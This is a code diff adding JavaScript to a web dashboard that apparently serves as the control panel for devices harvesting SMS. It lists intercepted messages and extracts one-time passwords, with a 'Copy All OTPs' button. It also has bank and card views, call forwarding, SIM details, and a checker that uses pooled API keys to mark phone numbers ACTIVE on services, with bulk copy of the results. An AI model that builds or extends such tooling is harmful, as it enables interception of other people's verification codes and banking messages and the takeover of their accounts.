+      </div>
+      ${t.operator ? `<div class="card mb">
+        <div class="ch">📡 Telecom</div>
+        <div style="display:flex;gap:12px;font-size:12px">
+          <span><strong>Operator:</strong> ${esc(t.operator)}</span>
+          <span><strong>Circle:</strong> ${esc(t.circle)}</span>
+          <span><strong>Prefix:</strong> ${esc(t.prefix)}</span>
+        </div>
+      </div>` : ''}
+      ${s.device_owners > 0 ? `<div class="card mb"><div class="ch">Device Owners (${s.device_owners})</div>
+        ${(r.device_owners || []).map(d => `<div style="font-size:11px;padding:3px 0;border-top:1px solid rgba(255,255,255,.04)">${esc(d.name || d.device_key)} · <span style="color:var(--tx3)">${esc(d.host)}</span></div>`).join('')}
+      </div>` : ''}
+      ${r.check_history?.length ? `<div class="card mb"><div class="ch">Check History (${r.check_history.length})</div>
+        <div style="max-height:160px;overflow-y:auto">${r.check_history.map(c => `
+          <div class="aline">
+            <span class="at">${(c.at || '').slice(0,16).replace('T',' ')}</span>
+            <span class="aa">${esc(c.service)}</span>
+            <span class="ad"><span class="b ${c.verdict==='ACTIVE'?'bg':'br'}">${esc(c.verdict)}</span> ${esc(c.operator || '')}</span>
+          </div>`).join('')}
+        </div>
+      </div>` : ''}
+      ${r.sms_mentions?.length ? `<div class="card mb"><div class="ch">SMS Mentions (${r.sms_mentions.length})</div>
+        <div style="max-height:160px;overflow-y:auto">${r.sms_mentions.map(m => `
+          <div class="sms-item" style="padding:7px 0">
+            <div class="sms-body">
+              <div class="sms-from">${esc(m.sender)}</div>
+              <div class="sms-txt">${esc(m.body)}</div>
+              ${m.otp ? `<span class="sms-otp-box" onclick="navigator.clipboard.writeText('${esc(m.otp)}');notify('Copied','ok')" style="display:inline-flex;margin-top:4px"><span class="sms-otp-code">${esc(m.otp)}</span></span>` : ''}
+            </div>
+          </div>`).join('')}
+        </div>
+      </div>` : ''}
+      <div style="display:flex;gap:7px;flex-wrap:wrap">
+        <button class="btn bp2 bsm" onclick="closeModal()">Close</button>
+        <button class="btn bo2 bsm" onclick="navigator.clipboard.writeText('+91${num}');notify('Copied','ok')">📋 Copy Number</button>
+      </div>`;
+  } catch (e) {
+    document.getElementById('dm-body').innerHTML = `<div style="color:var(--red)">${esc(e.message)}</div>`;
+  }
+}
+
+// ── Favorites Panel ───────────────────────────────────
+async function loadFavorites() {
+  try {
+    const r = await api('/api/v3/favorites');
+    return r.favorites || [];
+  } catch { return []; }
+}
+
+// ── API Key Manager ───────────────────────────────────
+async function loadApiKeyInfo() {
+  try {
+    const r = await api('/api/v3/checker/keys-info');
+    return r;
+  } catch { return {}; }
+}
+
+async function addApiKeys(keysText) {
+  const keys = keysText.split(/[\n,]+/).map(k => k.trim()).filter(Boolean);
+  if (!keys.length) { notify('No keys to add', 'err'); return; }
+  try {
+    const r = await api('/api/v3/checker/keys', { method: 'POST', body: JSON.stringify({ keys }) });
+    notify(`Added ${r.added} keys · pool: ${r.api_keys_count} · interval: ${r.effective_interval_ms}ms`, 'ok');
+  } catch (e) { notify(e.message, 'err'); }
+}
+
+async function clearApiKeys() {
+  if (!confirm('Remove all extra API keys? Env keys stay active.')) return;
+  try {
+    const r = await api('/api/v3/checker/keys', { method: 'DELETE' });
+    notify(r.message || 'Extra keys cleared', 'ok');
+  } catch (e) { notify(e.message, 'err'); }
+}
+
+// ── Check State Summary ───────────────────────────────
+async function loadCheckState(service = '') {
+  try {
+    const url = service ? `/api/v3/checker/state?service=${encodeURIComponent(service)}` : '/api/v3/checker/state';
+    const r = await api(url);
+    return r.services || [];
+  } catch { return []; }
+}
+
+// ── SMS Analytics per Device ──────────────────────────
+async function loadDeviceSmsAnalytics(deviceKey = '') {
+  try {
+    const url = deviceKey ? `/api/v3/devices/sms-analytics?device_key=${encodeURIComponent(deviceKey)}` : '/api/v3/devices/sms-analytics';
+    const r = await api(url);
+    return r.devices || [];
+  } catch { return []; }
+}
+
+// ── Dashboard Config Persistence ─────────────────────
+async function saveDashboardConfig(config) {
+  try {
+    await api('/api/v3/dashboard/config', { method: 'PUT', body: JSON.stringify(config) });
+  } catch {}
+}
+
+async function loadDashboardConfig() {
+  try {
+    const r = await api('/api/v3/dashboard/config');
+    return r.config || {};
+  } catch { return {}; }
+}
+
+// ── Poll Status Detail ────────────────────────────────
+async function loadPollStatusDetail() {
+  try {
+    const r = await api('/api/v3/firebase/poll-status');
+    return r;
+  } catch { return {}; }
+}
+
+// ── Verified Sync Trigger ─────────────────────────────
+async function triggerVerifiedSync() {
+  notify('Syncing verified numbers from Firebase…');
+  try {
+    const r = await api('/api/v3/devices/verified-sync', { method: 'POST' });
+    notify(`Sync done: ${r.accounts_synced} accounts · ${r.devices_seen} devices seen`, 'ok');
+    if (D.currentView === 'verified') loadVerified();
+  } catch (e) { notify(e.message, 'err'); }
+}
+
+// ── Snapshot Import ───────────────────────────────────
+async function importSnapshot(file) {
+  try {
+    const text = await file.text();
+    const json_data = JSON.parse(text);
+    const r = await api('/api/v3/import/snapshot', { method: 'POST', body: JSON.stringify(json_data) });
+    notify(`Imported: ${r.imported.aliases} aliases · ${r.imported.notes} notes · ${r.imported.tags} tags`, 'ok');
+  } catch (e) { notify(e.message, 'err'); }
+}
+
+// ── NDJSON Stream export helper ───────────────────────
+function streamResults(service = '', verdict = '', limit = 500) {
+  const params = new URLSearchParams();
+  if (D.token) params.set('key', D.token);
+  if (service) params.set('service', service);
+  if (verdict) params.set('verdict', verdict);
+  params.set('limit', limit);
+  window.open(`/api/v3/checker/results/stream?${params}`, '_blank');
+}
+
+// ── Batch alias/note/tag helpers ─────────────────────
+async function batchSetAliases(pairs) {
+  // pairs: [{device_key, alias}]
+  try {
+    await api('/api/devices/aliases/batch', { method: 'PUT', body: JSON.stringify(pairs) });
+    notify(`${pairs.length} aliases saved`, 'ok');
+  } catch (e) { notify(e.message, 'err'); }
+}
+
+// ── Enhanced Settings view — wire up new features ────
+const _origInitSettings = initSettings;
+initSettings = async function() {
+  _origInitSettings?.();
+  loadApiKeySection();
+  loadCheckStateSection();
+  loadImportSection();
+};
+
+async function loadApiKeySection() {
+  const container = document.getElementById('set-apikeys');
+  if (!container) return;
+  try {
+    const info = await loadApiKeyInfo();
+    container.innerHTML = `
+      <div style="font-size:12px;margin-bottom:8px">
+        <span class="b bg">${info.api_keys_count || 0} keys</span>
+        <span style="color:var(--tx3);margin-left:8px">interval: ${info.effective_interval_ms || '—'}ms · parallel: ${info.max_parallel_checks || 0}</span>
+      </div>
+      <textarea class="inp" id="new-keys-txt" rows="3" placeholder="Paste API keys, one per line or comma-separated…" style="margin-bottom:7px"></textarea>
+      <div style="display:flex;gap:7px">
+        <button class="btn bp2 bsm" onclick="addApiKeys(document.getElementById('new-keys-txt').value)">+ Add Keys</button>
+        <button class="btn br2 bsm" onclick="clearApiKeys()">✕ Clear Extra</button>
+        <button class="btn bo2 bsm" onclick="streamResults('','ACTIVE',1000)">↓ ACTIVE NDJSON</button>
+      </div>`;
+  } catch {}
+}
+
+async function loadCheckStateSection() {
+  const container = document.getElementById('set-chkstate');
+  if (!container) return;
+  try {
+    const svcs = await loadCheckState();
+    if (!svcs.length) { container.innerHTML = '<div class="empty">No check data yet</div>'; return; }
+    container.innerHTML = `<div class="tbl"><table>
+      <thead><tr><th>Service</th><th>Active</th><th>Empty</th><th>Unknown</th><th>Last Check</th></tr></thead>
+      <tbody>${svcs.map(s => `<tr>
+        <td style="font-weight:600">${esc(s.service)}</td>
+        <td style="color:var(--green)">${s.active}</td>
+        <td style="color:var(--red)">${s.empty}</td>
+        <td style="color:var(--tx3)">${s.unknown}</td>
+        <td style="font-size:10px;color:var(--tx4)">${(s.latest_check || '').slice(0,16).replace('T',' ')}</td>
+      </tr>`).join('')}</tbody></table></div>`;
+  } catch {}
+}
+
+function loadImportSection() {
+  const container = document.getElementById('set-import');
+  if (!container) return;
+  container.innerHTML = `
+    <div style="font-size:12px;color:var(--tx2);margin-bottom:8px">
+      Import a PRO X snapshot JSON to restore aliases, notes, and tags.
+    </div>
+    <input type="file" id="import-file" accept=".json" style="display:none" onchange="if(this.files[0])importSnapshot(this.files[0])"/>
+    <div style="display:flex;gap:7px;flex-wrap:wrap">
+      <button class="btn bp2 bsm" onclick="document.getElementById('import-file').click()">📂 Import Snapshot JSON</button>
+      <button class="btn bo2 bsm" onclick="exp('/api/export/snapshot.json')">↓ Export Current Snapshot</button>
+      <button class="btn bo2 bsm" onclick="exp('/api/v3/export/sms-full.csv')">↓ Full SMS CSV</button>
+      <button class="btn bo2 bsm" onclick="exp('/api/v3/export/sms-full.csv?otp_only=true')">↓ OTP CSV</button>
+    </div>`;
+}
+
+// ── OTP view enhancement — add Watch toggle ───────────
+const _origLoadOtp = loadOtp;
+loadOtp = async function() {
+  await _origLoadOtp();
+  // Wire watch button if present
+  const wb = document.getElementById('otp-watch-btn');
+  if (wb) wb.textContent = otpWatchSse ? '⏹ Stop Watch' : '⚡ Live Watch';
+};
+
+function toggleOtpWatch() {
+  if (otpWatchSse) stopOtpWatch();
+  else startOtpWatch();
+  const wb = document.getElementById('otp-watch-btn');
+  if (wb) wb.textContent = otpWatchSse ? '⏹ Stop Watch' : '⚡ Live Watch';
+}
+
+// ── Override verified view to add sync button ─────────
+const _origLoadVerified = loadVerified;
+loadVerified = async function() {
+  await _origLoadVerified();
+};
+
+// ── Device modal enhancement — alias + note + tag ────
+const _origOpenDevModal = openDevModal;
+openDevModal = async function(dkey) {
+  document.getElementById('dm-title').textContent = dkey;
+  document.getElementById('dm-body').innerHTML = '<div class="loader"><div class="spin"></div></div>';
+  document.getElementById('dev-modal').classList.add('on');
+  try {
+    const [sim, fwd, rate, aliases, notes] = await Promise.allSettled([
+      api(`/api/v3/devices/sim-info?device_key=${encodeURIComponent(dkey)}`),
+      api('/api/v3/call-forward/status'),
+      api(`/api/v3/devices/rate?device_key=${encodeURIComponent(dkey)}&hours=24`),
+      api('/api/devices/aliases'),
+      api('/api/devices/notes'),
+    ]);
+    const s = sim.status === 'fulfilled' ? sim.value.sim : {};
+    const f = (fwd.status === 'fulfilled' ? fwd.value.statuses || [] : []).find(x => x.device_key === dkey || x.raw_id === dkey.split(':')[1]);
+    const rates = rate.status === 'fulfilled' ? rate.value.rates || [] : [];
+    const devAlias = (aliases.status === 'fulfilled' ? aliases.value.aliases || [] : []).find(a => a.device_key === dkey);
+    const devNote = (notes.status === 'fulfilled' ? notes.value.notes || [] : []).find(n => n.device_key === dkey);
+    const shortKey = dkey.split(':').pop();
+    document.getElementById('dm-body').innerHTML = `
+      <div class="g2 mb">
+        <div class="st st-b"><div class="sl">SIM 1</div><div style="font-weight:700;margin-top:4px">${esc(s.sim1 || '—')}</div><div class="ss">${esc(s.sim1_carrier || '')}</div></div>
+        <div class="st st-p"><div class="sl">SIM 2</div><div style="font-weight:700;margin-top:4px">${esc(s.sim2 || '—')}</div><div class="ss">${esc(s.sim2_carrier || '')}</div></div>
+      </div>
+      <div class="g2 mb">
+        <div class="fg"><div class="fl">Alias</div>
+          <input class="inp" id="dm-alias" value="${esc(devAlias?.alias || '')}" placeholder="Device alias…"/>
+          <button class="btn bp2 bxs" style="margin-top:5px" onclick="setAlias('${esc(dkey)}',document.getElementById('dm-alias').value);notify('Alias saved','ok')">Save Alias</button>
+        </div>
+        <div class="fg"><div class="fl">Tag</div>
+          <input class="inp" id="dm-tag" value="" placeholder="e.g. production, test…"/>
+          <button class="btn bg2 bxs" style="margin-top:5px" onclick="setTag('${esc(dkey)}',document.getElementById('dm-tag').value)">Set Tag</button>
+        </div>
+      </div>
+      <div class="fg mb"><div class="fl">Note</div>
+        <textarea class="inp" id="dm-note" rows="2" placeholder="Private notes about this device…">${esc(devNote?.note || '')}</textarea>
+        <button class="btn bo2 bxs" style="margin-top:5px" onclick="setNote('${esc(dkey)}',document.getElementById('dm-note').value)">Save Note</button>
+      </div>
+      ${rates.length ? `<div class="card mb"><div class="ch">24h Event Rate</div>${rates.map(r => `<div style="display:flex;justify-content:space-between;padding:3px 0;border-top:1px solid rgba(255,255,255,.04);font-size:11px"><span style="color:var(--tx3)">${esc(r.type)}</span><span>${r.count}</span></div>`).join('')}</div>` : ''}
+      <div style="display:flex;gap:7px;flex-wrap:wrap;margin-top:8px">
+        <button class="btn bp2 bsm" onclick="closeModal();quickFwd('${esc(dkey)}')">📡 Fwd</button>
+        <button class="btn bo2 bsm" onclick="closeModal();viewDevSms('${esc(dkey)}')">SMS</button>
+        <button class="btn bo2 bsm" onclick="closeModal();viewDevCalls('${esc(dkey)}')">Calls</button>
+        <button class="btn bo2 bsm" onclick="closeModal();viewDevOtp('${esc(dkey)}')">OTP</button>
+        <button class="btn bo2 bsm" onclick="openNumberIntel('${esc(s.sim1 || shortKey)}')">🔍 Intel</button>
+        <button class="btn bo2 bsm" onclick="closeModal()">Close</button>
+      </div>`;
+  } catch (e) {
+    document.getElementById('dm-body').innerHTML = `<div style="color:var(--red)">${esc(e.message)}</div>`;
+  }
+};
+
+// ── Numbers table row — click for intel ───────────────
+const _origFilterNumbers = filterNumbers;
+filterNumbers = function() {
+  _origFilterNumbers();
+  // Patch number cells to open intel on click
+  document.querySelectorAll('#num-tbl td.mono').forEach(td => {
+    const num = td.textContent.replace(/\D/g, '');
+    if (num.length >= 10) {
+      td.style.cursor = 'pointer';
+      td.title = 'Click for intelligence report';
+      td.onclick = () => openNumberIntel(num);
+    }
+  });
+};
+
+// ── Checker results table — click number for intel ────
+const _origLoadCheckHistory = loadCheckHistory;
+loadCheckHistory = async function() {
+  await _origLoadCheckHistory();
+  document.querySelectorAll('#chk-tbody td.mono').forEach(td => {
+    const num = td.textContent.replace(/\D/g, '');
+    if (num.length >= 10) {
+      td.style.cursor = 'pointer';
+      td.title = '🔍 Intelligence';
+      td.onclick = () => openNumberIntel(num);
+    }
+  });
+};
+
+// ── Matrix — click number for intel ──────────────────
+const _origRunMatrix = runMatrix;
+runMatrix = async function() {
+  await _origRunMatrix();
+  document.querySelectorAll('.mat-tbl td.mono, #mat-out td[style*="font-weight:700"]').forEach(td => {
+    const num = td.textContent.replace(/\D/g, '');
+    if (num.length >= 10) {
+      td.style.cursor = 'pointer';
+      td.title = '🔍 Intelligence';
+      td.onclick = () => openNumberIntel(num);
+    }
+  });
+};
+
+// ── Boot extensions ───────────────────────────────────
+const _origBoot = window.addEventListener;
+window.addEventListener('DOMContentLoaded', () => {
+  // Start SSE if token already set
+  if (D.token) startMetricsSSE();
+  // Load dashboard config
+  loadDashboardConfig().then(config => {
+    if (config.nav_collapsed === 'true') document.body.classList.add('nav-off');
+  });
+}, { once: true });
+
+// ── Save nav state ────────────────────────────────────
+const _origToggleNav = toggleNav;
+toggleNav = function() {
+  _origToggleNav();
+  const off = document.body.classList.contains('nav-off');
+  saveDashboardConfig({ nav_collapsed: off ? 'true' : 'false' });
+};
+
+// ── Override go() to persist last view ───────────────
+const _origGo = go;
+go = function(view) {
+  _origGo(view);
+  saveDashboardConfig({ last_view: view });
+};
+
+// ── renderPollDetail (clean, no escaping issues) ──────
+async function renderPollDetail() {
+  const r = await loadPollStatusDetail();
+  const el = document.getElementById('fb-poll-detail');
+  if (!el) return;
+  const entries = Object.entries(r).filter(([k]) => k !== 'baselines');
+  el.innerHTML = entries.map(([k, v]) => `
+    <div style="display:flex;justify-content:space-between;padding:3px 0;
+      border-top:1px solid rgba(255,255,255,.025);font-size:11px">
+      <span style="color:var(--tx3)">${esc(k)}</span>
+      <span style="font-family:monospace">${esc(typeof v === 'object' ? JSON.stringify(v) : String(v))}</span>
+    </div>`).join('');
+  // Also show baselines
+  if (r.baselines?.length) {
+    el.innerHTML += `<div style="margin-top:8px;font-size:10px;font-weight:700;color:var(--tx3);text-transform:uppercase;letter-spacing:.07em">Baselines (${r.baselines.length})</div>`;
+    el.innerHTML += r.baselines.map(b => `
+      <div style="display:flex;gap:10px;padding:2px 0;border-top:1px solid rgba(255,255,255,.02);font-size:10px;font-family:monospace">
+        <span style="color:var(--tx3);overflow:hidden;text-overflow:ellipsis;max-width:220px">${esc(b.device_key)}</span>
+        <span style="color:var(--tx4)">${(b.established_at || '').slice(0,10)}</span>
+      </div>`).join('');
+  }
+}
+
+// ── SMS search across all loaded messages ─────────────
+function smsSearch(query) {
+  const q = query.toLowerCase().trim();
+  if (!q) return D.smsFull;
+  return D.smsFull.filter(m =>
+    m.sender.toLowerCase().includes(q) ||
+    m.body.toLowerCase().includes(q) ||
+    m.otp.includes(q) ||
+    m.device_name.toLowerCase().includes(q) ||
+    m.device_phone.includes(q) ||
+    m.sim0_phone.includes(q) ||
+    m.sim1_phone.includes(q)
+  );
+}
+
+// ── Quick global search overlay ───────────────────────
+document.getElementById('gsearch').addEventListener('keydown', function(e) {
+  if (e.key === 'Enter' && this.value.trim()) {
+    const q = this.value.trim();
+    // Determine best view
+    const isNum = /^\d{10,}$/.test(q.replace(/\D/g,''));
+    if (isNum) {
+      openNumberIntel(q);
+    } else if (D.smsFull.length) {
+      const results = smsSearch(q);
+      if (results.length) {
+        // Show results inline in SMS view
+        go('sms');
+        setTimeout(() => {
+          document.getElementById('sms-q').value = q;
+          filterSms();
+        }, 150);
+      }
+    } else {
+      go('sms');
+      setTimeout(() => {
+        document.getElementById('sms-q').value = q;
+        loadSms();
+      }, 150);
+    }
+    this.value = '';
+  }
+});
+
+// ── Keyboard shortcuts ────────────────────────────────
+document.addEventListener('keydown', function(e) {
+  if (e.target.tagName === 'INPUT' || e.target.tagName === 'TEXTAREA' || e.target.tagName === 'SELECT') return;
+  const map = {
+    'o': 'overview', 'd': 'devices', 's': 'sms',
+    'p': 'otp',      'c': 'checker', 'm': 'matrix',
+    'f': 'callforward', 'a': 'analytics', 'g': 'settings',
+    'n': 'numbers',  'b': 'bank',
+  };
+  if (e.key === '/' && !e.ctrlKey && !e.metaKey) {
+    e.preventDefault();
+    document.getElementById('gsearch').focus();
+    return;
+  }
+  if (e.key === 'Escape') {
+    closeModal();
+    document.getElementById('gsearch').blur();
+    return;
+  }
+  if (e.ctrlKey || e.metaKey || e.altKey) return;
+  if (map[e.key]) go(map[e.key]);
+});
+
+// ── Checklist results bulk copy ───────────────────────
+async function copyActiveNumbers(service = '') {
+  try {
+    const url = service
+      ? `/api/v3/checker/results/stream?verdict=ACTIVE&service=${encodeURIComponent(service)}&limit=5000`
+      : '/api/v3/checker/results/stream?verdict=ACTIVE&limit=5000';
+    const h = { 'Content-Type': 'application/json' };
+    if (D.token) h['Authorization'] = `Bearer ${D.token}`;
+    const r = await fetch(url, { headers: h });
+    const text = await r.text();
+    const nums = text.trim().split('\n').map(line => {
+      try { return JSON.parse(line).number; } catch { return ''; }
+    }).filter(Boolean);
+    await navigator.clipboard.writeText(nums.join('\n'));
+    notify(`Copied ${nums.length} ACTIVE numbers to clipboard`, 'ok');
+  } catch (e) { notify(e.message, 'err'); }
+}
+
+// ── Device SMS analytics modal trigger ───────────────
+async function viewDeviceSmsAnalytics(deviceKey) {
+  document.getElementById('dm-title').textContent = 'SMS Analytics';
+  document.getElementById('dm-body').innerHTML = '<div class="loader"><div class="spin"></div></div>';
+  document.getElementById('dev-modal').classList.add('on');
+  try {
+    const devs = await loadDeviceSmsAnalytics(deviceKey);
+    if (!devs.length) {
+      document.getElementById('dm-body').innerHTML = '<div class="empty">No SMS data</div>';
+      return;
+    }
+    const d = devs[0];
+    document.getElementById('dm-body').innerHTML = `
+      <div class="g3 mb">
+        <div class="st st-b"><div class="sl">Total SMS</div><div class="sv">${fmt(d.total)}</div></div>
+        <div class="st st-g"><div class="sl">OTPs</div><div class="sv">${fmt(d.otp)}</div></div>
+        <div class="st st-y"><div class="sl">Bank</div><div class="sv">${fmt(d.bank)}</div></div>
+      </div>
+      <div class="card mb"><div class="ch">Top Senders</div>
+        ${d.top_senders.map(([s, c]) => `
+          <div style="display:flex;justify-content:space-between;padding:4px 0;border-top:1px solid rgba(255,255,255,.04);font-size:12px">
+            <span>${esc(s)}</span><span style="color:var(--tx2)">${c}</span>
+          </div>`).join('')}
+      </div>
+      <button class="btn bo2 bsm" onclick="closeModal()">Close</button>`;
+  } catch (e) {
+    document.getElementById('dm-body').innerHTML = `<div style="color:var(--red)">${esc(e.message)}</div>`;
+  }
+}
+
+// ── OTP view filter by phone number ──────────────────
+document.getElementById('otp-phone')?.addEventListener('input', function() {
+  filterOtp();
+});
+
+// ── Auto-refresh SMS every 30s when on sms/otp/bank view ─
+setInterval(() => {
+  if (['sms','otp','bank'].includes(D.currentView)) {
+    loadSms().then(() => {
+      if (D.currentView === 'otp') loadOtp();
+      if (D.currentView === 'bank') loadBank();
+    });
+  }
+}, 30000);
+
+// ── Copy all OTPs from current list ──────────────────
+async function copyAllOtps() {
+  const list = D.otpFull.filter(m => m.otp);
+  if (!list.length) { notify('No OTPs to copy', 'warn'); return; }
+  const text = list.map(m => `${m.otp}  [${m.sender}]`).join('\n');
+  await navigator.clipboard.writeText(text);
+  notify(`Copied ${list.length} OTPs to clipboard`, 'ok');
+}
+
+// ── Print/export current check results as text ────────
+function printCheckResults() {
+  const rows = document.querySelectorAll('#chk-tbody tr');
+  if (!rows.length) { notify('No results to print', 'warn'); return; }
+  const lines = [...rows].map(r => {
+    const cells = [...r.querySelectorAll('td')].map(c => c.textContent.trim());
+    return `${cells[1]} | ${cells[2]} | ${cells[0]} | ${cells[3]}`;
+  });
+  const win = window.open('', '_blank');
+  win.document.write(`<pre style="font-family:monospace;font-size:13px;padding:20px">${lines.join('\n')}</pre>`);
+  win.document.close();
+  win.print();
+}
+
+// ── Checker view: add bulk copy + print buttons ───────
+const _origLoadCheckHistory2 = loadCheckHistory;
+loadCheckHistory = async function() {
+  await _origLoadCheckHistory2();
+  const tbody = document.getElementById('chk-tbody');
+  if (!tbody) return;
+  // Wire up number cells for intel on click
+  tbody.querySelectorAll('td.mono').forEach(td => {
+    const num = td.textContent.replace(/\D/g, '');
+    if (num.length >= 10) {
+      td.style.cursor = 'pointer';
+      td.title = '🔍 Click for intelligence report';
+      td.onclick = () => openNumberIntel(num);
+    }
+  });
+};
+
+// ── Hotkey help overlay ───────────────────────────────
+function showHotkeyHelp() {
+  document.getElementById('dm-title').textContent = 'Keyboard Shortcuts';
+  document.getElementById('dm-body').innerHTML = `
+    <div style="display:grid;grid-template-columns:1fr 1fr;gap:4px;font-size:12px">
+      ${[
+        ['/', 'Focus search'], ['Esc', 'Close modal / blur'],
+        ['O', 'Overview'], ['D', 'Devices'],
+        ['S', 'SMS Feed'], ['P', 'OTP Extractor'],
+        ['C', 'Checker'], ['M', 'Matrix'],
+        ['F', 'Call Forwarding'], ['A', 'Analytics'],
+        ['N', 'Numbers'], ['B', 'Bank & Cards'],
+        ['G', 'Settings'], ['', ''],
+      ].map(([k, d]) => k ? `
+        <div style="display:flex;align-items:center;gap:8px;padding:5px 0;border-top:1px solid rgba(255,255,255,.04)">
+          <kbd style="background:var(--s1);border:1px solid var(--s2);border-radius:4px;padding:2px 7px;font-family:monospace;font-size:11px">${esc(k)}</kbd>
+          <span style="color:var(--tx2)">${esc(d)}</span>
+        </div>` : '<div></div>').join('')}
+    </div>
+    <div style="margin-top:12px;font-size:11px;color:var(--tx3)">
+      Type a 10+ digit number in search → opens Number Intelligence.<br>
+      Type any text → jumps to SMS Feed with filter applied.
+    </div>
+    <button class="btn bo2 bsm" style="margin-top:12px" onclick="closeModal()">Close</button>`;
+  document.getElementById('dev-modal').classList.add('on');
+}
+
+// Wire ? key to show hotkey help
+document.addEventListener('keydown', e => {
+  if ((e.key === '?' || (e.key === '/' && e.shiftKey)) &&
+      e.target.tagName !== 'INPUT' && e.target.tagName !== 'TEXTAREA') {
+    e.preventDefault();
+    showHotkeyHelp();
+  }
+});
+
+// ═══════════════════════════════════════════════════════
+// FINAL WIRES — New backend endpoints hooked into UI
+// ═══════════════════════════════════════════════════════
+
+// ── SMS Full-Text Search ──────────────────────────────
+async function smsFullSearch(query, filters = {}) {
+  const params = new URLSearchParams({ q: query, limit: 100, ...filters });
+  try {
+    const r = await api(`/api/v3/sms/search?${params}`);
+    return r.results || [];
+  } catch (e) { notify(e.message, 'err'); return []; }
+}
+
+// ── Recheck EMPTY numbers for a service ──────────────
+async function recheckEmpty(service) {
+  if (!service) { notify('Select a service first', 'err'); return; }
+  notify(`Rechecking EMPTY numbers for ${service}…`);
+  try {
+    const r = await api(`/api/v3/checker/recheck-empty?service=${encodeURIComponent(service)}&limit=50`, { method: 'POST' });
+    notify(`Queued ${r.queued}/${r.total} EMPTY numbers for recheck`, r.queued > 0 ? 'ok' : 'warn');
+    if (r.queued > 0) setTimeout(loadCheckHistory, 5000);
+  } catch (e) { notify(e.message, 'err'); }
+}
+
+// ── DB Optimize ───────────────────────────────────────
+async function dbOptimize() {
+  notify('Optimizing DB — creating indexes + VACUUM…');
+  try {
+    const r = await api('/api/v3/db/optimize', { method: 'POST' });
+    notify(`DB optimized: ${r.indexes_created_or_verified?.length || 0} indexes · ${r.errors?.length || 0} errors`, r.ok ? 'ok' : 'warn');
+  } catch (e) { notify(e.message, 'err'); }
+}
+
+// ── Extended Health Check ─────────────────────────────
+async function runExtendedHealth() {
+  document.getElementById('dm-title').textContent = 'System Health Check';
+  document.getElementById('dm-body').innerHTML = '<div class="loader"><div class="spin"></div><span>Probing components…</span></div>';
+  document.getElementById('dev-modal').classList.add('on');
+  try {
+    const r = await api('/api/v3/health/extended');
+    const statusColor = r.status === 'ok' ? 'var(--green)' : 'var(--yellow)';
+    document.getElementById('dm-body').innerHTML = `
+      <div class="st mb" style="border-color:${statusColor === 'var(--green)' ? 'rgba(16,185,129,.3)' : 'rgba(234,179,8,.3)'}">
+        <div class="sl">Overall Status</div>
+        <div class="sv" style="color:${statusColor}">${esc(r.status?.toUpperCase())}</div>
+        <div class="ss">uptime ${fmt(r.uptime_seconds)}s · v${esc(r.version)}</div>
+      </div>
+      ${Object.entries(r.components || {}).map(([name, comp]) => `
+        <div style="padding:8px 0;border-top:1px solid rgba(255,255,255,.04)">
+          <div style="display:flex;align-items:center;gap:8px;margin-bottom:4px">
+            <span style="font-weight:700;font-size:12px">${esc(name)}</span>
+            ${Array.isArray(comp) ? '' : `<span class="b ${comp.ok !== false ? 'bg' : 'br'}">${comp.ok !== false ? 'OK' : 'FAIL'}</span>`}
+            ${comp.latency_ms != null ? `<span style="font-size:10px;color:var(--tx3)">${comp.latency_ms}ms</span>` : ''}
+          </div>
+          ${comp.probes ? comp.probes.map(p => `
+            <div style="display:flex;gap:8px;font-size:10px;padding:2px 0;color:var(--tx3)">
+              <span class="b ${p.ok ? 'bg' : 'br'}" style="font-size:9px">${p.ok ? 'OK' : 'FAIL'}</span>
+              <span>${esc(p.host)}</span>
+              ${p.latency_ms != null ? `<span>${p.latency_ms}ms</span>` : ''}
+              ${p.error ? `<span style="color:var(--red)">${esc(p.error)}</span>` : ''}
+            </div>`).join('') : ''}
+          ${comp.error ? `<div style="font-size:10px;color:var(--red);margin-top:2px">${esc(comp.error)}</div>` : ''}
+        </div>`).join('')}
+      <button class="btn bo2 bsm" style="margin-top:12px" onclick="closeModal()">Close</button>`;
+  } catch (e) {
+    document.getElementById('dm-body').innerHTML = `<div style="color:var(--red)">${esc(e.message)}</div>`;
+  }
+}
+
+// ── Checker: add Recheck Empty + Copy Active buttons ─
+const _origLoadCheckHistoryFinal = loadCheckHistory;
+loadCheckHistory = async function() {
+  await _origLoadCheckHistoryFinal();
+  // Inject action buttons above table if not present
+  const existing = document.getElementById('chk-action-row');
+  if (!existing) {
+    const tbl = document.querySelector('#view-checker .tbl');
+    if (tbl) {
+      const row = document.createElement('div');
+      row.id = 'chk-action-row';
+      row.style.cssText = 'display:flex;gap:7px;margin-bottom:10px;flex-wrap:wrap';
+      row.innerHTML = `
+        <button class="btn bo2 bsm" onclick="recheckEmpty(document.getElementById('chk-svc').value)">↻ Recheck EMPTY</button>
+        <button class="btn bo2 bsm" onclick="copyActiveNumbers(document.getElementById('chk-svc').value)">📋 Copy ACTIVE</button>
+        <button class="btn bo2 bsm" onclick="printCheckResults()">🖨 Print</button>`;
+      tbl.parentNode.insertBefore(row, tbl);
+    }
+  }
+};
+
+// ── Settings: add more maintenance buttons ───────────
+const _origInitSettingsFinal = initSettings;
+initSettings = async function() {
+  await _origInitSettingsFinal?.();
+  // Wire extra buttons if not present
+  const sysInfo = document.getElementById('set-sys');
+  if (sysInfo && !document.getElementById('btn-health-check')) {
+    const btn = document.createElement('div');
+    btn.style.cssText = 'display:flex;gap:7px;flex-wrap:wrap;margin-top:12px';
+    btn.innerHTML = `
+      <button class="btn bp2 bsm" id="btn-health-check" onclick="runExtendedHealth()">🩺 Full Health Check</button>
+      <button class="btn bo2 bsm" onclick="dbOptimize()">⚡ Optimize DB Indexes</button>
+      <button class="btn bo2 bsm" onclick="showHotkeyHelp()">⌨ Keyboard Shortcuts</button>`;
+    sysInfo.parentNode.appendChild(btn);
+  }
+};
+
+// ── OTP view: add copy all button ─────────────────────
+const _origLoadOtpFinal = loadOtp;
+loadOtp = async function() {
+  await _origLoadOtpFinal?.();
+  const ph = document.querySelector('#view-otp .ph-r');
+  if (ph && !document.getElementById('btn-copy-otps')) {
+    const btn = document.createElement('button');
+    btn.id = 'btn-copy-otps';
+    btn.className = 'btn bo2 bsm';
+    btn.textContent = '📋 Copy All OTPs';
+    btn.onclick = copyAllOtps;
+    ph.appendChild(btn);
+  }
+};
+
+// ── Numbers view: use full-text search endpoint ───────
+document.getElementById('num-q')?.addEventListener('keydown', async function(e) {
+  if (e.key === 'Enter' && this.value.trim().length > 2) {
+    const q = this.value.trim();
+    // If it looks like a number, open intel
+    if (/^\d{10,}$/.test(q.replace(/\D/g, ''))) {
+      openNumberIntel(q);
+    }
+  }
+});
+
+</script>
+</body>
